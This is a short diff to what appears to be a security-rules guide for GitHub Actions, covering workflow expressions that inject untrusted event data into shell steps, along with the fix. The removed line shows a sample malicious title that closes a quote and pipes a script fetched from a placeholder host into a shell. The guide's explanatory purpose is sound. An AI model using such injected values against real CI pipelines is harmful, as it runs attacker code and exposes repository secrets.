@@ -25,7 +25,7 @@ Fix: use `pull_request` for builds and tests. If you need the privileged trigger
 
 ## R04 untrusted input in run
 
-`${{ github.event.* }}` is expanded before the shell sees it. A title like `"; curl bad | sh #` becomes part of the script.
+`${{ github.event.* }}` is expanded before the shell sees it. A crafted title that closes the quote and appends a command becomes part of the script.
 
 Fix: map the value to an environment variable and quote it.
 
